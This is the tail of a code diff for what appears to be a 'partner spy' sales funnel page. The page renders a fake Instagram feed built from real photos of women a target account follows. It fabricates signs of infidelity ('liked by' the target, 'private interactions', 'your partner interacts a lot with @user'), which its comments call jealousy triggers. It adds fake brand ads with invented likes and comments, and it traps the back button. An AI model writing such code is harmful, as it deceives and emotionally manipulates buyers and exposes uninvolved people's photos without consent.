+                '<span class="ph-av">' + cimg('', item.profile_pic_url || profile.profile_pic_url, item.username || TARGET, {}) + '</span>' +
+                '<div><div class="ph-name">' + uname + (profile.is_verified ? VBADGE : '') + '</div></div>' +
+                '<span class="ph-more">···</span>' +
+            '</div>' +
+            media +
+            '<div class="post-actions">' + heartSvg(i % 2 === 0) + commentSvg() + shareSvg() + saveSvg() + '</div>' +
+            '<div class="post-likes">' + likes + ' J\'aime</div>' +
+            (caption ? '<div class="post-caption"><b>' + uname + '</b> ' + caption + ' <span class="pc-more">plus</span></div>' : '') +
+            '<div class="post-time">' + esc(timeAgo(p.taken_at)) + '</div>' +
+        '</article>';
+    }
+
+    /* Post de alguem que o alvo segue (mesmo genero) — usa a foto de perfil
+       real como midia. Da a sensacao de feed real do Instagram. */
+    var followCaptions = ['Ambiance dimanche ☀️', 'ce lieu me manque déjà', 'bons moments avec des gens biens ❤️', 'nouvelle semaine, nouveaux objectifs ✨', 'retour sur le week-end 📸', 'reconnaissante 🙏', 'la plus belle journée 💫'];
+    function hiPhoto(u) { return (IG.getProxyImageUrlHi ? IG.getProxyImageUrlHi(u, 750) : proxy(u)) || ''; }
+    function followPostCard(u, i) {
+        var uname = esc(u.username || 'user');
+        var likesN = Math.floor(400 + Math.random() * 4200);
+        var cap = followCaptions[i % followCaptions.length];
+        // Gatilho de ciume: em parte dos posts, mostra que o ALVO curtiu a foto
+        // dela ("Liked by @alvo and N others") -> implica interacao do parceiro.
+        var likedByTarget = (i % 2 === 0);
+        var likesLine = likedByTarget
+            ? 'Aimé par <b>' + esc(TARGET) + '</b> et ' + fmt(likesN) + ' autres'
+            : fmt(likesN) + ' J\'aime';
+        var flagged = (i % 3 === 0);
+        var innerMedia = cimg('post-media', u.profile_pic_url, u.username || u.full_name || 'user', { media: true, lazy: true, size: 750, follow: u.username || 'user' });
+        var flagChip = flagged ? '<span class="feed-flag" data-cta="1">⚠️ ' + (11 + (i * 4) % 14) + ' interactions privées</span>' : '';
+        var media = '<div class="pm-wrap">' + innerMedia + flagChip + '</div>';
+        var alertLine = flagged
+            ? '<div class="post-alert" data-cta="1">⚠️ Ton/ta partenaire interagit beaucoup avec <b>@' + uname + '</b> <span>Voir pourquoi &rsaquo;</span></div>'
+            : '';
+        return '<article class="post">' +
+            '<div class="post-head">' +
+                '<span class="ph-av">' + cimg('', u.profile_pic_url, u.username || u.full_name || 'user', {}) + '</span>' +
+                '<div><div class="ph-name">' + uname + (u.is_verified ? VBADGE : '') + '</div></div>' +
+                '<span class="ph-more">···</span>' +
+            '</div>' +
+            media +
+            '<div class="post-actions">' + heartSvg(likedByTarget) + commentSvg() + shareSvg() + saveSvg() + '</div>' +
+            '<div class="post-likes">' + likesLine + '</div>' +
+            '<div class="post-caption"><b>' + uname + '</b> ' + esc(cap) + '</div>' +
+            alertLine +
+            '<div class="post-time">il y a ' + (1 + (i % 5)) + ' jours</div>' +
+        '</article>';
+    }
+
+    /* Post "patrocinado" de marca real — carrossel de FOTOS reais (Unsplash) +
+       logo da marca (Clearbit). Parece um anuncio de verdade do Instagram:
+       varias imagens deslizaveis, badge "1/3", CTA "Shop now". */
+    function ph(id) { return 'https://images.unsplash.com/photo-' + id + '?auto=format&fit=crop&w=640&h=640&q=75'; }
+    var PIX = { // pool de fotos reais por categoria (todas Unsplash estaveis)
+        fitness: ['1517836357463-d25dfeac3438', '1571019613454-1cb2f99b2d8b', '1541534741688-6078c6bfb5c5', '1534438327276-14e5300c3a48', '1483721310020-03333e577078', '1546483875-ad9014c88eba', '1526506118085-60ce8714f8c5'],
+        fashion: ['1490481651871-ab68de25d43d', '1483985988355-763728e1935b', '1445205170230-053b83016050', '1539109136881-3be0616acf4b', '1467043237213-65f2da53396f', '1441984904996-e0b6ba687e04', '1479064555552-3ef4979f8908'],
+        beauty:  ['1596462502278-27bfdc403348', '1522335789203-aabd1fc54bc9', '1512496015851-a90fb38ba796', '1487412947147-5cebf100ffc2', '1620916566398-39f1143ab7be', '1571875257727-256c39da42af'],
+        coffee:  ['1509042239860-f550ce710b93', '1461023058943-07fcbe16d735', '1447933601403-0c6688de566e', '1495474472287-4d71bcdd2085', '1517701550927-30cf4ba1dba5'],
+        music:   ['1511671782779-c97d3d27a1d4', '1484704849700-f032a568e944', '1493225457124-a3eb161ffa5f', '1470225620780-dba8ba36b745', '1493655161922-ef98929de9d8'],
+        energy:  ['1517649763962-0c623066013b', '1541252260730-0412e8e2108e', '1552674605-db6ffd4facb5', '1461896836934-ffe607ba8211', '1622543925917-763c34d1a86e'],
+        tech:    ['1511707171634-5f897ff02aa9', '1592286927505-1def25e64d33', '1523275335684-37898b6baf30', '1505740420928-5e560c06d30e'],
+        travel:  ['1507525428034-b723cf961d3e', '1476514525535-07fb3b4ae5f1', '1469854523086-cc02fe5d8800', '1502920917128-1aa500764cbd']
+    };
+    // Numero deterministico 0..(mod-1) a partir de uma string (p/ variacao estavel).
+    function hstr(s, mod) { var h = 0; for (var i = 0; i < s.length; i++) { h = (h * 31 + s.charCodeAt(i)) >>> 0; } return h % mod; }
+    // Retorna N fotos da categoria, girando o inicio pra nao repetir sempre as mesmas.
+    function pics(cat, n, salt) {
+        var pool = PIX[cat] || PIX.fashion;
+        var start = hstr((salt || cat) + '', pool.length);
+        var out = [];
+        for (var i = 0; i < n; i++) out.push(ph(pool[(start + i) % pool.length]));
+        return out;
+    }
+    var BRANDS_F = [
+        { name: 'Sephora', handle: 'sephora', domain: 'sephora.com', cat: 'beauty', cap: 'Les nouveautés viennent d\'arriver 💄 Découvre ton prochain glow.', cta: 'Acheter' },
+        { name: 'Zara', handle: 'zara', domain: 'zara.com', cat: 'fashion', cap: 'La nouvelle collection est là. Faite pour toi.', cta: 'Acheter' },
+        { name: 'Gymshark', handle: 'gymshark', domain: 'gymshark.com', cat: 'fitness', cap: 'Entraîne-toi comme jamais. Nouvelle collection dispo.', cta: 'En savoir plus' },
+        { name: 'Starbucks', handle: 'starbucks', domain: 'starbucks.com', cat: 'coffee', cap: 'Tes favoris d\'automne sont de retour ☕', cta: 'Commander' },
+        { name: 'H&M', handle: 'hm', domain: 'hm.com', cat: 'fashion', cap: 'Styles frais, prix de tous les jours. Explore la sélection.', cta: 'Acheter' },
+        { name: 'Fenty Beauty', handle: 'fentybeauty', domain: 'fentybeauty.com', cat: 'beauty', cap: 'Des teintes pour chaque carnation. Trouve la tienne 💫', cta: 'Acheter' },
+        { name: 'Lululemon', handle: 'lululemon', domain: 'lululemon.com', cat: 'fitness', cap: 'Sens-toi au top. Bouge au top. Nouveautés.', cta: 'Acheter' },
+        { name: 'Dior', handle: 'dior', domain: 'dior.com', cat: 'beauty', cap: 'Le nouveau parfum dont tout le monde parle ✨', cta: 'Découvrir' },
+        { name: 'Airbnb', handle: 'airbnb', domain: 'airbnb.com', cat: 'travel', cap: 'Ta prochaine escapade est à un clic 🌍', cta: 'Réserver' }
+    ];
+    var BRANDS_M = [
+        { name: 'Nike', handle: 'nike', domain: 'nike.com', cat: 'fitness', cap: 'Just Do It. Nouveautés disponibles.', cta: 'Acheter' },
+        { name: 'Adidas', handle: 'adidas', domain: 'adidas.com', cat: 'fitness', cap: 'Impossible n\'est rien. Équipe-toi.', cta: 'Acheter' },
+        { name: 'Spotify', handle: 'spotify', domain: 'spotify.com', cat: 'music', cap: 'Ta bande-son, partout 🎧', cta: '3 mois gratuits' },
+        { name: 'Red Bull', handle: 'redbull', domain: 'redbull.com', cat: 'energy', cap: 'Red Bull donne des aiiiles ⚡', cta: 'En savoir plus' },
+        { name: 'Under Armour', handle: 'underarmour', domain: 'underarmour.com', cat: 'fitness', cap: 'La seule voie, c\'est d\'avancer. Nouveau matériel dispo.', cta: 'Acheter' },
+        { name: 'Puma', handle: 'puma', domain: 'puma.com', cat: 'fitness', cap: 'Forever Faster. Découvre la nouvelle collection.', cta: 'Acheter' },
+        { name: 'Samsung', handle: 'samsung', domain: 'samsung.com', cat: 'tech', cap: 'Le nouveau Galaxy est là. Fais ce que tu croyais impossible.', cta: 'En savoir plus' },
+        { name: 'Beats', handle: 'beatsbydre', domain: 'beatsbydre.com', cat: 'music', cap: 'Entends la différence. Powerbeats, toute la journée 🎧', cta: 'Acheter' },
+        { name: 'Booking.com', handle: 'bookingcom', domain: 'booking.com', cat: 'travel', cap: 'Réserve ton évasion. Des millions de logements dans le monde.', cta: 'Réserver' }
+    ];
+    // Logo da marca: unavatar (traz o logo/avatar real, preenche o circulo) ->
+    // favicon do Google (sz alta) -> iniciais. Cadeia de fallback robusta.
+    function brandLogo(domain) { return 'https://unavatar.io/' + domain + '?fallback=false'; }
+    function brandLogoFallback(domain) { return 'https://www.google.com/s2/favicons?domain=' + domain + '&sz=128'; }
+    var __spSeq = 0;
+    // Contadores/comentarios fake porem realistas (nomes + numeros consistentes).
+    var SP_COMMENTERS = ['jess.moraes', 'the.daily.feed', 'marcusog', 'lu.ferraz', 'itsdanix', 'r.almeida'];
+    function sponsoredCard(b, i) {
+        var likeN = 9000 + hstr(b.handle + 'l', 60000);
+        var likes = fmt(likeN);
+        var comN = 120 + hstr(b.handle + 'c', 3800);
+        var commenter = SP_COMMENTERS[hstr(b.handle, SP_COMMENTERS.length)];
+        var logo = brandLogo(b.domain);
+        var logoFb = brandLogoFallback(b.domain);
+        var initFb = initials(b.name);
+        // 1 a 3 fotos (feed real mistura foto unica e carrossel), estavel por marca
+        var nSlides = 1 + hstr(b.handle + 's', 3);
+        var photos = pics(b.cat, nSlides, b.handle);
+        var isCarousel = photos.length > 1;
+        var cid = 'spc' + (__spSeq++);
+        var slides = photos.map(function (u, k) {
+            var seed = encodeURIComponent(b.handle + k);
+            return '<div class="sp-slide"><img src="' + esc(u) + '" alt="" loading="lazy" ' +
+                'onerror="this.onerror=null;this.src=\'https://picsum.photos/seed/' + seed + '/640/640\'"></div>';
+        }).join('');
+        var dots = photos.map(function (_, k) { return '<i class="' + (k === 0 ? 'on' : '') + '"></i>'; }).join('');
+        // Logo: onerror encadeia unavatar -> favicon -> iniciais
+        var logoImg = '<img src="' + esc(logo) + '" alt="' + esc(b.name) + '" style="background:#fff;object-fit:cover" ' +
+            'onerror="this.onerror=function(){this.onerror=null;this.src=\'' + esc(initFb) + '\';this.style.objectFit=\'cover\';this.style.padding=\'0\'};this.src=\'' + esc(logoFb) + '\';this.style.objectFit=\'contain\';this.style.padding=\'3px\'">';
+        return '<article class="post">' +
+            '<div class="post-head">' +
+                '<span class="ph-av">' + logoImg + '</span>' +
+                '<div><div class="ph-name">' + esc(b.handle) + VBADGE + '</div><div class="ph-sub">Sponsorisé</div></div>' +
+                '<span class="ph-more">···</span>' +
+            '</div>' +
+            '<div class="sp-carousel" id="' + cid + '">' +
+                (isCarousel ? '<div class="sp-count">1/' + photos.length + '</div>' : '') +
+                '<div class="sp-track" data-dots="' + cid + '-d">' + slides + '</div>' +
+                (isCarousel ? '<div class="sp-dots" id="' + cid + '-d">' + dots + '</div>' : '') +
+            '</div>' +
+            '<div class="sp-cta"><span>' + esc(b.cta) + '</span><svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 6 15 12 9 18"/></svg></div>' +
+            '<div class="post-actions">' + heartSvg(false) + commentSvg() + shareSvg() + saveSvg() + '</div>' +
+            '<div class="post-likes">' + likes + ' J\'aime</div>' +
+            '<div class="post-caption"><b>' + esc(b.handle) + '</b> ' + esc(b.cap) + '</div>' +
+            '<div class="post-comments">Voir les ' + fmt(comN) + ' commentaires</div>' +
+            '<div class="post-comment-line"><b>' + esc(commenter) + '</b> ' + (i % 2 ? 'il me le faut 😍' : 'je viens de commander ! 🔥') + '</div>' +
+            '<div class="post-time">il y a ' + (2 + hstr(b.handle + 't', 20)) + ' h · Sponsorisé</div>' +
+        '</article>';
+    }
+
+    /* Atualiza os dots + contador conforme o usuario desliza o carrossel. */
+    function initCarousels() {
+        document.querySelectorAll('.sp-carousel').forEach(function (car) {
+            var track = car.querySelector('.sp-track');
+            var dots = car.querySelector('.sp-dots');
+            var count = car.querySelector('.sp-count');
+            if (!track) return;
+            var total = track.children.length;
+            track.addEventListener('scroll', function () {
+                var idx = Math.round(track.scrollLeft / track.clientWidth);
+                if (count) count.textContent = (idx + 1) + '/' + total;
+                if (dots) Array.prototype.forEach.call(dots.children, function (d, k) {
+                    d.className = (k === idx ? 'on' : '');
+                });
+            }, { passive: true });
+        });
+    }
+
+    function renderFeed() {
+        var host = el('feed');
+        var html = '';
+        var targetG = (window.InstaPeople && window.InstaPeople.getTargetGender && window.InstaPeople.getTargetGender()) || null;
+        var BRANDS = (targetG === 'male') ? BRANDS_M : BRANDS_F;
+        var fIdx = 0, bIdx = 0;
+        function nextFollow() { var u = people.length ? people[fIdx % people.length] : null; fIdx++; return u; }
+        function nextBrand() { var b = BRANDS[bIdx % BRANDS.length]; bIdx++; return b; }
+
+        var block = 0;
+        var valid = posts.filter(function (p) { return p && p.post; });
+
+        // 1) Posts reais do alvo, e apos CADA um uma mulher real que ele segue
+        //    (gatilho de ciume). 1 anuncio no topo para parecer feed real.
+        valid.slice(0, 6).forEach(function (item, i) {
+            html += postCard(item, i); block++;
+            if (i === 0) { html += sponsoredCard(nextBrand(), block++); }
+            var f = nextFollow(); if (f) { html += followPostCard(f, block++); }
+        });
+
+        // 2) Enche o resto do feed com MAIS fotos de mulheres reais (ate ~10 no
+        //    total) intercalando um anuncio a cada 4 blocos.
+        var womenTarget = Math.min(people.length || 0, 12);
+        var guard = 0;
+        while (fIdx < womenTarget && guard++ < 40) {
+            var f2 = nextFollow(); if (!f2) break;
+            html += followPostCard(f2, block++);
+            if (block % 4 === 0) html += sponsoredCard(nextBrand(), block++);
+        }
+
+        // 3) Fallback extremo: nada real ainda -> garante conteudo com anuncios.
+        if (!html) {
+            for (var k = 0; k < 6; k++) {
+                if (k % 3 === 1) html += sponsoredCard(nextBrand(), k);
+                else { var f3 = nextFollow(); html += f3 ? followPostCard(f3, k) : sponsoredCard(nextBrand(), k); }
+            }
+        }
+        host.innerHTML = html;
+        initCarousels();
+        // Selos/alertas de ciume levam direto ao CTA (alta intencao)
+        Array.prototype.forEach.call(host.querySelectorAll('[data-cta]'), function (n) {
+            n.addEventListener('click', function (e) { e.stopPropagation(); goCta(); });
+        });
+    }
+
+    /* ---------------- Fotos reais em HD das mulheres ----------------
+       O feed abre rapido com a foto de perfil (150px). Aqui puxamos, em
+       segundo plano, o post real (imagem em ~1080px) de cada mulher e
+       trocamos a midia -> fotos NITIDAS. Cache em localStorage evita
+       refazer chamadas. 1 request por perfil (usa o pk ja salvo). */
+    var WOMEN_CACHE_KEY = 'women_post_photos';
+    function readWomenCache() { try { return JSON.parse(localStorage.getItem(WOMEN_CACHE_KEY) || '{}') || {}; } catch (e) { return {}; } }
+    function writeWomenCache(c) { try { localStorage.setItem(WOMEN_CACHE_KEY, JSON.stringify(c)); } catch (e) {} }
+
+    function bestPostImage(json) {
+        var arr = (json && (json.items || json.posts || (json.data && json.data.posts))) || [];
+        for (var i = 0; i < arr.length; i++) {
+            var it = arr[i].node || arr[i];
+            var cands = (it.image_versions2 && it.image_versions2.candidates) ||
+                (it.carousel_media && it.carousel_media[0] && it.carousel_media[0].image_versions2 && it.carousel_media[0].image_versions2.candidates);
+            if (cands && cands.length) {
+                var best = cands.slice().filter(function (c) { return c && c.url && c.url.toLowerCase().indexOf('.heic') === -1; })
+                    .sort(function (a, b) { return (b.width || 0) - (a.width || 0); })[0] || cands[0];
+                if (best && best.url) return best.url;
+            }
+        }
+        return '';
+    }
+
+    function swapWomanPhoto(uname, rawUrl) {
+        // Troca a foto de perfil (150px) pela foto REAL do post (~1080px) da
+        // mulher. Usa a cascata de fontes (weserv -> URL crua -> alt) para nao
+        // quebrar se uma origem falhar; ao esgotar, cai no bloco cinza.
+        var cands = (IG.getImageCandidates ? IG.getImageCandidates(rawUrl) : []);
+        if (!cands.length) { var p = proxy(rawUrl); if (p) cands = [p]; }
+        if (!cands.length) return;
+        Array.prototype.forEach.call(document.querySelectorAll('[data-follow]'), function (node) {
+            if (node.getAttribute('data-follow') !== uname) return;
+            var img = node;
+            if (node.tagName !== 'IMG') {
+                img = document.createElement('img');
+                img.className = 'post-media'; img.loading = 'lazy'; img.alt = '';
+                img.setAttribute('data-follow', uname);
+                if (node.parentNode) node.parentNode.replaceChild(img, node);
+            }
+            img.removeAttribute('data-fb-final'); // midia: sem foto real -> bloco cinza
+            img.setAttribute('data-cands', JSON.stringify(cands));
+            img.setAttribute('data-ci', '0');
+            img.setAttribute('referrerpolicy', 'no-referrer');
+            img.onerror = function () { window.__igImgCascade(this); };
+            img.src = cands[0];
+        });
+    }
+
+    var __womenEnhancing = false;
+    async function enhanceWomenPhotos() {
+        if (__womenEnhancing || !IG.fetchUserPosts) return;
+        __womenEnhancing = true;
+        try {
+            var cache = readWomenCache();
+            // Foca em perfis ABERTOS (privados nao expoem posts). Tenta ate 8.
+            var targets = (people || []).filter(function (u) { return u && u.username && !u.is_private; }).slice(0, 8);
+            for (var i = 0; i < targets.length; i++) {
+                var u = targets[i], uname = u.username;
+                if (cache[uname]) { swapWomanPhoto(uname, cache[uname]); continue; }
+                if (!u.pk) continue;
+                try {
+                    var json = await IG.fetchUserPosts(u.pk);
+                    var url = bestPostImage(json);
+                    if (url) { cache[uname] = url; writeWomenCache(cache); swapWomanPhoto(uname, url); }
+                } catch (e) {}
+            }
+        } catch (e) {}
+        __womenEnhancing = false;
+    }
+
+    /* ---------------- Render + auto-heal ---------------- */
+    function renderAll() {
+        loadData();
+        setNavAvatar();
+        renderStories();
+        renderFeed();
+        try { enhanceWomenPhotos(); } catch (e) {}
+    }
+    renderAll();
+
+    // Se o usuario caiu direto na feed (sem passar pelo funil/analyzing) os
+    // dados reais podem nao existir -> mostramos fallback e buscamos sozinhos,
+    // re-renderizando com as fotos reais das mulheres que o alvo segue.
+    if (!hasRealData() && TARGET && TARGET !== 'profile' && IG.fetchCompleteData) {
+        var __healTries = 0;
+        (function heal() {
+            IG.fetchCompleteData(TARGET).then(function () {
+                renderAll();
+                if (!hasRealData() && __healTries++ < 1) setTimeout(heal, 1500);
+            }).catch(function () {});
+        })();
+    }
+
+    /* ---------------- Nav wiring ---------------- */
+    el('navDm').addEventListener('click', function () { location.href = carry('direct.html'); });
+    el('topDm').addEventListener('click', function () { location.href = carry('direct.html'); });
+    el('navProfile').addEventListener('click', goCta);
+    el('navHome').addEventListener('click', function () { window.scrollTo({ top: 0, behavior: 'smooth' }); });
+    el('navReels').addEventListener('click', goCta);
+    el('navSearch').addEventListener('click', goCta);
+    el('topHeart').addEventListener('click', goCta);
+
+    /* ---------------- Keep user in funnel ---------------- */
+    try { history.pushState(null, '', location.href); } catch (e) {}
+    window.addEventListener('popstate', function () {
+        location.href = carry('direct.html');
+    });
+})();
+</script>
+</body>
+</html>
